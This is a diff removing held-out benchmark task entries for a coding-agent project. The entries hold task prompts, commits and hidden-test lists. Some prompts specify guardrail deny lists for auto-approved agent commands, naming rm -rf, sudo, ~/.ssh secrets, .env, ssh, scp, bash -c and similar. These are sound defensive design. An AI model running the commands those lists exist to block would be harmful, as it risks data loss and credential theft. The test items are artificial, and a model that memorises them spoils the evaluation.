@@ -441,501 +441,6 @@
   "split": "dev-pr"
  },
  {
-  "id": "pr191",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 191,
-  "title": "Ollama gate: every Ollama call takes its turn on the GPU",
-  "base": "5c816921c0af4060cf093d8c59fdcfde70fd2c43",
-  "reference_commit": "5d94a29873c760eafef7a6ea12972c65d4a55cc6",
-  "scope": [
-   "scripts/gpu-gate.sh",
-   "scripts/gpu-wait.sh",
-   "scripts/gpu_queue_page.html",
-   "src/mentat/gpugate.py",
-   "src/mentat/gpuqueue.py",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_gpugate.py::test_caller_that_gives_up_leaves_the_queue tests/test_gpugate.py::test_job_under_the_lock_passes_and_others_queue tests/test_gpugate.py::test_model_calls_take_turns_and_stream_whole tests/test_gpugate.py::test_other_calls_are_never_held tests/test_gpugate.py::test_refuses_non_loopback"
-  ],
-  "fail_to_pass": [
-   "tests/test_gpugate.py::test_caller_that_gives_up_leaves_the_queue",
-   "tests/test_gpugate.py::test_job_under_the_lock_passes_and_others_queue",
-   "tests/test_gpugate.py::test_model_calls_take_turns_and_stream_whole",
-   "tests/test_gpugate.py::test_other_calls_are_never_held",
-   "tests/test_gpugate.py::test_refuses_non_loopback"
-  ],
-  "prompt": "The GPU queue only coordinates callers that use the wrapper script, so direct Ollama requests (mentat, benches, or bare CLI calls) can collide on the GPU. Add a local-only forwarding gate (`src/mentat/gpugate.py`) that sits in front of Ollama and serializes model calls behind the existing GPU lock, plus integrate its queue state into `gpuqueue.py`.\n- Accept `--listen host:port` and `--upstream host:port`; refuse non-loopback bind addresses with a non-zero exit and an error mentioning `local-only`.\n- Read lock and gate-state file paths from env vars `MENTAT_GPU_LOCK` and `MENTAT_GPU_GATE_STATE` (falling back to the default `~/.cache/mentat/` paths).\n- Model-call endpoints (such as `/api/generate`, `/api/chat`, embeddings, and `/v1/*` completions/responses) wait first-come first-served for the lock and stream responses through byte-for-byte without dropping lines. Non-model endpoints such as `/api/tags` are never held.\n- A caller whose process or ancestor already holds the lock passes straight through without deadlocking, while other callers queue.\n- Track state as JSON with `running` (null when idle) and `waiting` (list). A queued caller that disconnects before getting a turn must be removed from `waiting`.\n- `gpuqueue.py --json` merges gate waiters into its `waiting` list with `\"on\": \"gate\"`.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_gpugate.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr184",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 184,
-  "title": "Mode colours: Ask is violet, so it no longer looks like Auto",
-  "base": "d8d847c57bf4b9d508c0a6320eada23d8bea7d15",
-  "reference_commit": "c25a1c18db3bfa0f709d9b1ab028285cb9f03e3e",
-  "scope": [
-   "scripts/uicheck/real/mode-accents.json",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/package.json",
-   "vscode-extension/settings/settings.css"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_mode_colors.py::test_mode_accents_are_distinct_and_readable"
-  ],
-  "fail_to_pass": [
-   "tests/test_mode_colors.py::test_mode_accents_are_distinct_and_readable"
-  ],
-  "prompt": "In VS Code, the Ask mode accent (sand) and Auto mode accent (spice) look almost the same — both warm oranges (around ΔE 28). Give each of the four modes (`ask`, `edit`, `auto`, `worm`) a clearly distinct, readable Dune-palette accent in both dark and light themes (for example making Ask violet instead of sand, and darkening any light accents that lack contrast).\n- In the panel CSS, define `--m-<name>: #rrggbb` tokens under `body` (dark) and overrides under `body.vscode-light` (light), and map `body.m-ask`, `body.m-edit`, `body.m-auto`, and `body.m-worm` each to `--mode-accent: var(--m-<name>)`.\n- Every pair of mode accents must have CIE76 ΔE >= 35 in both dark and light.\n- Every mode accent must have WCAG contrast >= 4.5:1 against dark backgrounds (`#181818`, `#191a1b`, `#1e1e1e`) and light backgrounds (`#f8f8f8`, `#ffffff`, `#f3f3f3`).",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_mode_colors.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr183",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 183,
-  "title": "Reactions mean one thing: only 👀 👍 ✅ ✋, meaning on hover",
-  "base": "206ec9d43fca349fc4a4a61967bc091a0b097746",
-  "reference_commit": "d8d847c57bf4b9d508c0a6320eada23d8bea7d15",
-  "scope": [
-   "scripts/uicheck/recipes/reactions.json",
-   "scripts/uicheck/run.mjs",
-   "scripts/vscode-real-check.mjs",
-   "src/mentat/orchestrator.py",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_react.py::test_a_reaction_rejected_twice_still_acknowledges tests/test_react.py::test_a_rejected_reaction_is_sent_back_once tests/test_react.py::test_a_rejected_reaction_with_words_keeps_the_words tests/test_react.py::test_only_four_reactions_each_with_a_short_meaning tests/test_react.py::test_reaction_emoji_takes_names_and_rejects_the_rest tests/test_react.py::test_stop_gets_a_raised_hand"
-  ],
-  "fail_to_pass": [
-   "tests/test_react.py::test_a_reaction_rejected_twice_still_acknowledges",
-   "tests/test_react.py::test_a_rejected_reaction_is_sent_back_once",
-   "tests/test_react.py::test_a_rejected_reaction_with_words_keeps_the_words",
-   "tests/test_react.py::test_only_four_reactions_each_with_a_short_meaning",
-   "tests/test_react.py::test_reaction_emoji_takes_names_and_rejects_the_rest",
-   "tests/test_react.py::test_stop_gets_a_raised_hand"
-  ],
-  "prompt": "The conductor's `react` tool currently accepts arbitrary emojis like heart or party popper and falls back to thumbs-up on junk, so reactions have no consistent meaning. Restrict reactions to exactly four fixed emojis, each with a short meaning shown on hover/focus (no native title tooltip).\n- Expose `orchestrator.REACTIONS` as an ordered dict with keys `[\"👀\", \"👍\", \"✅\", \"✋\"]` and values of at most 6 words each. Make the `react` tool's `emoji` parameter schema use that exact `enum`, and remove heart (`❤`) from the tool description and `ORCHESTRATOR_SYSTEM`.\n- `reaction_emoji(value)` still normalizes valid names/variants (e.g. `:thumbsup:`, `done`, `eyes`, `raised_hand`, variation selector `\\ufe0f`), but returns `None` for anything outside the four (including `❤️`, `heart`, `🎉`, mixed text like `sure ✅`, long sentences, empty string, and `None`).\n- `take_reaction(tool_calls)` returns a 3-tuple `(emoji, rest_calls, rejected)`.\n- If the model emits a rejected reaction with no reply text, send a tool error back once naming `👀 👍 ✅ ✋` and re-ask (keeping the retry out of saved `orchestrator.messages`); if rejected a second time, acknowledge with `👍` so the message is never dropped.\n- If a rejected reaction accompanies real reply text, keep the reply text with `reaction = None` and do not re-ask.\n- Handling a stop request (`stop_worker`) sets `reaction` to `✋`.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_react.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr181",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 181,
-  "title": "Short tooltips, popovers kept inside the panel, and own Auto presets that really ask",
-  "base": "ef4fab2e085a9007fe2da419ac7f4d5e6b51aa67",
-  "reference_commit": "206ec9d43fca349fc4a4a61967bc091a0b097746",
-  "scope": [
-   "scripts/uicheck/real/own-preset.json",
-   "scripts/vscode-real-check.mjs",
-   "scripts/webcheck.mjs",
-   "src/mentat/agent.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/media/panel.html",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "preset_asks"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_auto_presets.py::test_own_preset_ask_beats_the_safe_allowlist"
-  ],
-  "fail_to_pass": [
-   "tests/test_auto_presets.py::test_own_preset_ask_beats_the_safe_allowlist"
-  ],
-  "prompt": "When a user creates a custom Auto preset with an `ask` list (for example `ask: [\"ls\"]`), commands already on the safe allowlist still run without prompting. Make a preset's `ask` list override the safe allowlist (and also shorten overlong tooltips and cap popover height inside the panel).\n- Add `agent.preset_asks(ui, command)` which returns true when Auto mode is active (`ui.auto_edit`) and any part of the command (including chained commands such as `ls -la && pwd`) matches the preset's `ask` list, even if the safe allowlist (`_auto_allowed`) would otherwise permit it.\n- Return false for non-matching commands and whenever Auto mode is off.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_auto_presets.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr179",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 179,
-  "title": "One accent per mode: button, composer border and active rail dot",
-  "base": "60b51817a617464ff528c5836061eb60491c099e",
-  "reference_commit": "34f9c118146464734116c37305e63f96a7d94df6",
-  "scope": [
-   "scripts/uicheck/real/mode-accents.json",
-   "scripts/webcheck.mjs",
-   "src/mentat/agent.py",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/media/panel.html",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/media/rail.css",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_shai_hulud.py::test_mode_note_and_system_prompt"
-  ],
-  "fail_to_pass": [
-   "tests/test_shai_hulud.py::test_mode_note_and_system_prompt"
-  ],
-  "prompt": "Each mode needs one consistent accent across its button, composer border, and active rail dot, and Shai-Hulud's chat mode line is too long when listing full folder paths inline. Shorten the Shai-Hulud notice to a single compact line and carry the folder list for hover display.\n- When `set_mode` turns on `shai-hulud` with folders, emit a `mode_note` event (not `info`) with `mode: \"shai-hulud\"`, concise `text` like `\"Shai-Hulud loose in 1 folder\"` (pluralized for multiple), and `folders` containing the resolved folder path strings.\n- Keep `SHAI-HULUD MODE` and the resolved folder path(s) in the agent's system prompt while active, and remove that section when switching back to another mode (emitting a `mode_note` containing `\"back under the sand\"`).",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_shai_hulud.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr175",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 175,
-  "title": "Worker worktrees: each task edits in its own branch, with an undoable checkpoint per step",
-  "base": "38db181ba2fcb3a4fc9d5c2836f53c17c76cb1c6",
-  "reference_commit": "04727670ec3516b74144c2efb708afd49f2b8722",
-  "scope": [
-   "scripts/uicheck/recipes/checkpoints.json",
-   "scripts/uicheck/run.mjs",
-   "scripts/uicheck/serve.py",
-   "scripts/vscode-real-check.mjs",
-   "src/mentat/agent.py",
-   "src/mentat/cli.py",
-   "src/mentat/orchestrator.py",
-   "src/mentat/worktree.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "list_checkpoints",
-   "txt"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_worktrees.py::test_a_command_that_may_write_moves_first tests/test_worktrees.py::test_absolute_paths_into_the_checkout_are_mapped tests/test_worktrees.py::test_checklist_step_done_is_a_checkpoint tests/test_worktrees.py::test_checkpoints_and_restore tests/test_worktrees.py::test_first_write_moves_into_a_worktree tests/test_worktrees.py::test_not_a_git_repo_edits_in_place tests/test_worktrees.py::test_orchestrator_keeps_one_worktree_per_chat tests/test_worktrees.py::test_reads_stay_in_the_checkout_until_a_change tests/test_worktrees.py::test_uncommitted_changes_come_along"
-  ],
-  "fail_to_pass": [
-   "tests/test_worktrees.py::test_a_command_that_may_write_moves_first",
-   "tests/test_worktrees.py::test_absolute_paths_into_the_checkout_are_mapped",
-   "tests/test_worktrees.py::test_checklist_step_done_is_a_checkpoint",
-   "tests/test_worktrees.py::test_checkpoints_and_restore",
-   "tests/test_worktrees.py::test_first_write_moves_into_a_worktree",
-   "tests/test_worktrees.py::test_not_a_git_repo_edits_in_place",
-   "tests/test_worktrees.py::test_orchestrator_keeps_one_worktree_per_chat",
-   "tests/test_worktrees.py::test_reads_stay_in_the_checkout_until_a_change",
-   "tests/test_worktrees.py::test_uncommitted_changes_come_along"
-  ],
-  "prompt": "When a worker edits files, it currently modifies the user's checkout directly (and switches branches there). Isolate each chat's worker edits in a git worktree on its own branch, with undoable checkpoint commits.\n- When `Workspace.use_worktree` is true in a git repo, reads and allowlisted read-only commands stay in the checkout (`ws.worktree` remains `None`). The first write or non-allowlisted command creates a worktree (excluded from `git status` on the checkout) on a `mentat/<slug>` branch derived from `ws.task_hint` (ignoring a leading `Original request: `), carries uncommitted tracked changes along, sets `ws.home` to the original checkout and `ws.root` to the worktree, leaves the checkout's branch and files untouched, mentions `worktree` in the tool output, and emits a `worktree` UI event. Non-git repos edit in place.\n- Map absolute paths pointing into `ws.home` into `ws.root` for both file tools and shell commands.\n- Add `mentat.worktree` with `list_checkpoints(wt)` (dicts with `sha`, `label`, `n`, `files`) and `restore(wt, sha)` returning `(ok, msg)`. Restoring creates a new commit (so an undo can be undone) and returns `(False, ...)` for a bad SHA without touching the checkout. Add `ws.checkpoint(label)` returning `None` when nothing changed.\n- Completing a `checklist` step (`done: N`) automatically creates checkpoint `step N: <step text>`, emits a `checkpoint` event, and updates the system prompt to include the worktree path.\n- In `Orchestrator(..., worktrees=True, transcript_dir=...)`, keep one worktree per chat across worker runs and reload (restored from `transcript_dir`), checkpoint each run, mention the branch name and checkpoint count in the report (e.g. `2 checkpoints`), expose `o.worktree` and `o.restore_checkpoint(sha)`, and have `o.clear()` detach `o.worktree` while leaving the branch and worktree files intact.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_worktrees.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr172",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 172,
-  "title": "Shai-Hulud: blue mode line in the chat and a shimmering composer border",
-  "base": "637db071ed68fd82707590c6fc7d9ff9c1dcf8dc",
-  "reference_commit": "6691d79596b1181b1ca4b12cdf843a7709627b9c",
-  "scope": [
-   "scripts/uicheck/recipes/shai-hulud.json",
-   "src/mentat/agent.py",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_shai_hulud.py::test_mode_note_and_system_prompt"
-  ],
-  "fail_to_pass": [
-   "tests/test_shai_hulud.py::test_mode_note_and_system_prompt"
-  ],
-  "prompt": "Turning Shai-Hulud mode on currently sends an `info` event, which the panel renders like an assistant reply when idle, and the model isn't told which folders are unlocked in its system prompt. Emit a dedicated mode line and update the system prompt instead (plus add a blue shimmering composer border).\n- When `json_repl` handles `set_mode` for `shai-hulud` with `folders`, emit a `mode_note` event (`mode: \"shai-hulud\"`, `text` containing the resolved folder path) and do not emit an `info` event mentioning `Shai-Hulud`.\n- Include `SHAI-HULUD MODE` and the resolved folder path(s) in the agent's system prompt (`messages[0]`).\n- When `set_mode` switches back to another mode (e.g. `edit`), emit a `mode_note` whose `text` contains `\"back under the sand\"` and remove `SHAI-HULUD MODE` from the system prompt.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_shai_hulud.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr169",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 169,
-  "title": "Conductor react tool: an emoji instead of a reply for acks and steers",
-  "base": "df7101cc5f7d92ed047c3428530287aadc74bb09",
-  "reference_commit": "30786873a03c51f4a3b9bc0d4a9ff6014c53e646",
-  "scope": [
-   "scripts/uicheck/recipes/reactions.json",
-   "src/mentat/agent.py",
-   "src/mentat/orchestrator.py",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "reaction",
-   "reaction_emoji",
-   "take_reaction"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_react.py::test_a_reaction_written_as_text_becomes_a_reaction tests/test_react.py::test_ack_gets_a_reaction_and_no_reply tests/test_react.py::test_json_repl_emits_and_saves_the_reaction tests/test_react.py::test_mid_run_steer_gets_a_thumbs_up_instead_of_a_reply tests/test_react.py::test_react_is_a_conductor_tool_with_a_short_rule tests/test_react.py::test_react_never_replaces_work_the_person_asked_for tests/test_react.py::test_reaction_emoji_normalises_names_and_junk"
-  ],
-  "fail_to_pass": [
-   "tests/test_react.py::test_a_reaction_written_as_text_becomes_a_reaction",
-   "tests/test_react.py::test_ack_gets_a_reaction_and_no_reply",
-   "tests/test_react.py::test_json_repl_emits_and_saves_the_reaction",
-   "tests/test_react.py::test_mid_run_steer_gets_a_thumbs_up_instead_of_a_reply",
-   "tests/test_react.py::test_react_is_a_conductor_tool_with_a_short_rule",
-   "tests/test_react.py::test_react_never_replaces_work_the_person_asked_for",
-   "tests/test_react.py::test_reaction_emoji_normalises_names_and_junk"
-  ],
-  "prompt": "Short acknowledgements (like \"ok thanks\") and mid-run steer messages currently produce full reply bubbles from the conductor. Give the conductor a `react` tool so it can attach an emoji to the user's message instead of replying when no words are needed.\n- Add `react(emoji)` to `ORCHESTRATOR_TOOLS` and document the rule in `ORCHESTRATOR_SYSTEM` mentioning `react(emoji)` and `Never react instead of answering`.\n- Add `reaction_emoji(value)` normalizing emoji names/wrappers (e.g. `:thumbsup:` -> `👍`, `heart` -> `❤️`, `sure ✅` -> `✅`, junk/long sentences -> `👍`) and `take_reaction(tool_calls)` returning `(emoji, rest_calls)`.\n- On a react-only turn (even if the model also put short filler text), `orch.submit()` returns `(\"\", False)`, sets `orch.reaction` to the emoji, and does not append an assistant message to `orch.messages`. A text-only reply like `\"(reacted 👀)\"` is also treated as a reaction.\n- Never let `react` replace a work request: if the user asked for actual work, still dispatch a worker.\n- When a mid-run message is steered into an active worker via `steer_worker`, return `(\"\", True)` with `orch.reaction == \"👍\"`.\n- In `json_repl`, emit `{\"type\": \"reaction\", \"emoji\": emoji}`, emit `done` with `text: \"\"` and truthy `reacted`, store `reaction` on the user message in `a.messages` and `a._visible_messages()`, and add no assistant message.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_react.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr167",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 167,
-  "title": "Auto presets: Default, Aggressive, and your own",
-  "base": "bd0716c2b67d19f85fbd0012fbd71fc88b8323dc",
-  "reference_commit": "8af353ef99fd8f5178ccaf6f224146ff19272f40",
-  "scope": [
-   "scripts/uicheck/recipes/auto-presets.json",
-   "src/mentat/agent.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/media/panel.html",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "preset_runs",
-   "txt"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_auto_presets.py::test_aggressive_keeps_its_guardrails tests/test_auto_presets.py::test_aggressive_runs_inside_the_project tests/test_auto_presets.py::test_default_runs_nothing_extra tests/test_auto_presets.py::test_off_outside_auto_mode tests/test_auto_presets.py::test_own_preset_allow_and_ask tests/test_auto_presets.py::test_set_mode_carries_the_preset"
-  ],
-  "fail_to_pass": [
-   "tests/test_auto_presets.py::test_aggressive_keeps_its_guardrails",
-   "tests/test_auto_presets.py::test_aggressive_runs_inside_the_project",
-   "tests/test_auto_presets.py::test_default_runs_nothing_extra",
-   "tests/test_auto_presets.py::test_off_outside_auto_mode",
-   "tests/test_auto_presets.py::test_own_preset_allow_and_ask",
-   "tests/test_auto_presets.py::test_set_mode_carries_the_preset"
-  ],
-  "prompt": "Auto mode should support presets so users can choose how freely commands run without leaving Auto mode: Default, Aggressive, and user-defined presets.\n- Add `agent.auto_preset(spec)` (accepting `\"default\"`, `\"aggressive\"`, or a dict with `name`, `base` (`default`|`aggressive`), `allow` prefixes, and `ask` prefixes) returning a preset dict with `name`, `label`, and `aggressive` flag (or `None` when not in Auto mode).\n- Add `agent.preset_runs(ui, command)` returning true only while `ui.auto_edit` is true:\n  - `default` runs nothing beyond the existing safe allowlist.\n  - `aggressive` allows commands whose path-like arguments stay inside the project (e.g. `touch`, `mkdir`, `cp`, `npm install`, `python3 script.py`, `git push origin topic`, `make 2>&1 | tail -5`), while still rejecting guardrailed or opaque commands (`rm -rf`/`-f`, `git push --force`, `git reset --hard`, `git rebase`, `git checkout --`, `sudo`, `.env`, secrets like `~/.ssh/...`, paths outside the project or `~`, `$VARS`, `cd ..`, `xargs`, `ssh`, `bash -c`).\n  - Custom presets honor `allow` prefixes (including inside pipes and `&&` chains) and let `ask` prefixes block commands even on an `aggressive` base.\n- In `json_repl`, `{\"type\": \"set_mode\", \"mode\": \"auto\", \"preset\": ...}` emits a `mode` event carrying `preset` (with `name`); switching to `edit` sets `preset` to `None`, `ui.auto_preset = None`, and `ui.auto_edit = False`.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_auto_presets.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr166",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 166,
-  "title": "Working memory and code map for small-context models (switches, off by default)",
-  "base": "536d571432b02f6760e220ab9fb964c32792b72b",
-  "reference_commit": "c52b78e11ccdbe55e5b9df106541cd979e355ed7",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/cli.py",
-   "src/mentat/codemap.py",
-   "src/mentat/memory.py"
-  ],
-  "new_names": [
-   "CodeMap",
-   "WorkingMemory",
-   "_task_idx",
-   "code_map",
-   "codemap",
-   "rebuild",
-   "wm",
-   "working_memory"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_small_context.py::test_cli_flags_set_env tests/test_small_context.py::test_code_map_switch_adds_tool_and_hint tests/test_small_context.py::test_distill_facts tests/test_small_context.py::test_find_symbol_methods_similar_and_refresh tests/test_small_context.py::test_grep_hint tests/test_small_context.py::test_rebuild_keeps_prefix_and_starts_tail_at_assistant tests/test_small_context.py::test_switches_default_off tests/test_small_context.py::test_trim_rebuilds_with_working_memory tests/test_small_context.py::test_trim_unchanged_without_working_memory"
-  ],
-  "fail_to_pass": [
-   "tests/test_small_context.py::test_cli_flags_set_env",
-   "tests/test_small_context.py::test_code_map_switch_adds_tool_and_hint",
-   "tests/test_small_context.py::test_distill_facts",
-   "tests/test_small_context.py::test_find_symbol_methods_similar_and_refresh",
-   "tests/test_small_context.py::test_grep_hint",
-   "tests/test_small_context.py::test_rebuild_keeps_prefix_and_starts_tail_at_assistant",
-   "tests/test_small_context.py::test_switches_default_off",
-   "tests/test_small_context.py::test_trim_rebuilds_with_working_memory",
-   "tests/test_small_context.py::test_trim_unchanged_without_working_memory"
-  ],
-  "prompt": "Small-context models grep blindly and re-read masked tool outputs. Add two opt-in switches (both OFF by default) for working memory and a code map, plus CLI flags to enable them.\n- Env vars `MENTAT_WORKING_MEMORY` and `MENTAT_CODE_MAP` default off (`agent.working_memory` and `agent.code_map` falsy, `agent.codemap` is `None`; no `find_symbol` tool or prompt mention). CLI `mentat agent --working-memory --code-map` sets both env vars to `\"1\"`.\n- Code map (`mentat.codemap.CodeMap(root)`): when `MENTAT_CODE_MAP=1`, add tool `find_symbol(symbol)` and mention it in the system prompt. `find(symbol)` returns the definition (`<path>:<start>-<end> def <name>`, or `method <name> (in <Class>)` for `Class.method`) plus call sites (`<path>:<line>:...`), suggests `Similar names` on misses, returns `error: [fix-arg]...` for invalid names containing spaces, and refreshes when file mtime updates. `grep_hint(command)` returns a hint containing `<path>:<line>` for a grep of a known symbol, else `\"\"`.\n- Working memory (`mentat.memory`): `WorkingMemory(root)` exposes `facts` (dict), `add(tool, args, output)` returning one-line summaries (`read <path> lines <start>-<end>: has <sym>:<line>, ...`, `search '<pattern>': ...` with `<path>:<line>`, ``ran `<cmd>`: <last line>``, marking prior facts for an edited file with ` (before an edit)`, and `<tool>(<path>) failed...` on errors), and `note(goal)` containing `Goal: <goal>` and `- <fact>` lines.\n- `memory.rebuild(messages, task_idx, note, tail=...)` preserves `messages[:task_idx + 1]`, inserts `{\"role\": \"user\", \"content\": note}`, and keeps the trailing messages starting at an `assistant` message.\n- With `MENTAT_WORKING_MEMORY=1`, `Agent.trim()` uses `a._task_idx` and `a.wm` to rebuild the conversation with the system prompt and task intact and a user note starting with `\"(Working memory\"` containing the facts; without it, `trim()` keeps the existing in-place `\"(old output removed to save space)\"` masking.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_small_context.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr165",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 165,
-  "title": "Shai-Hulud mode: no approvals, but only inside folders you pick",
-  "base": "b4c5e366182cf5fcc5723b2d4cc459f08cc69c13",
-  "reference_commit": "bd0716c2b67d19f85fbd0012fbd71fc88b8323dc",
-  "scope": [
-   "scripts/uicheck/recipes/shai-hulud.json",
-   "scripts/uicheck/serve.py",
-   "src/mentat/access.py",
-   "src/mentat/agent.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/media/panel.html",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "in_worm",
-   "txt",
-   "worm_command_ok",
-   "worm_folder_refusal"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_shai_hulud.py::test_anything_reaching_outside_still_asks tests/test_shai_hulud.py::test_commands_inside_the_folders_run tests/test_shai_hulud.py::test_edits_and_reads_inside_only tests/test_shai_hulud.py::test_home_and_system_folders_refused tests/test_shai_hulud.py::test_off_when_no_folders tests/test_shai_hulud.py::test_set_mode_message"
-  ],
-  "fail_to_pass": [
-   "tests/test_shai_hulud.py::test_anything_reaching_outside_still_asks",
-   "tests/test_shai_hulud.py::test_commands_inside_the_folders_run",
-   "tests/test_shai_hulud.py::test_edits_and_reads_inside_only",
-   "tests/test_shai_hulud.py::test_home_and_system_folders_refused",
-   "tests/test_shai_hulud.py::test_off_when_no_folders",
-   "tests/test_shai_hulud.py::test_set_mode_message"
-  ],
-  "prompt": "Users want a high-autonomy \"Shai-Hulud\" mode that skips command, edit, and read approvals — but strictly confined to folders the user explicitly picked, refusing home and system directories.\n- Add `access.worm_folder_refusal(path, home=...)` returning a non-empty reason when `path` is the home folder, contains home, is `/` or a system folder like `/usr`, or does not exist; return `\"\"` for an existing safe subfolder such as `~/Downloads`.\n- Add `agent.in_worm(ui, path)` and `agent.worm_command_ok(ui, command)`, both returning false when `ui.worm` is empty. `in_worm` matches paths inside any folder in `ui.worm` (relative paths resolved from the project). `ui.approve_access(...)` auto-returns `\"once\"` for paths inside `ui.worm`.\n- `worm_command_ok` allows commands (including `rm -rf`, `mv`, `git push`, `npm install`, `find -delete`, `curl -o`, pipes) whose path-like arguments stay inside `ui.worm`, and returns false for anything reaching outside or opaque (`~`, `/`, `..`, other dirs, `$VARS`, backticks, `cd ..`, `xargs`, `bash -c`, `python3 -c`, `sudo`, `scp`, `rsync`, `host:path`, heredocs, `env`).\n- In `json_repl`, `{\"type\": \"set_mode\", \"mode\": \"shai-hulud\", \"folders\": [...]}` validates each folder (emitting an `error` event mentioning `home folder` for refused ones), keeps only accepted resolved folders in `ui.worm`, sets `ui.auto_edit = True`, and emits a `mode` event with `mode: \"shai-hulud\"` and the accepted `folders` list.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_shai_hulud.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr162",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 162,
-  "title": "Always allow: remember each part of a pipe or && chain",
-  "base": "eaee84a57175e638c02929ac560d44418b5754d5",
-  "reference_commit": "357b162ef27caa5b1115fa7c2d88e67d0c13ea65",
-  "scope": [
-   "src/mentat/agent.py",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "split_chain"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_command_rules.py::test_chain_of_allowlisted_parts_needs_no_rule tests/test_command_rules.py::test_chain_of_two_unlisted_commands tests/test_command_rules.py::test_pipe_remembers_prefixes_not_the_exact_text tests/test_command_rules.py::test_split_chain"
-  ],
-  "fail_to_pass": [
-   "tests/test_command_rules.py::test_chain_of_allowlisted_parts_needs_no_rule",
-   "tests/test_command_rules.py::test_chain_of_two_unlisted_commands",
-   "tests/test_command_rules.py::test_pipe_remembers_prefixes_not_the_exact_text",
-   "tests/test_command_rules.py::test_split_chain"
-  ],
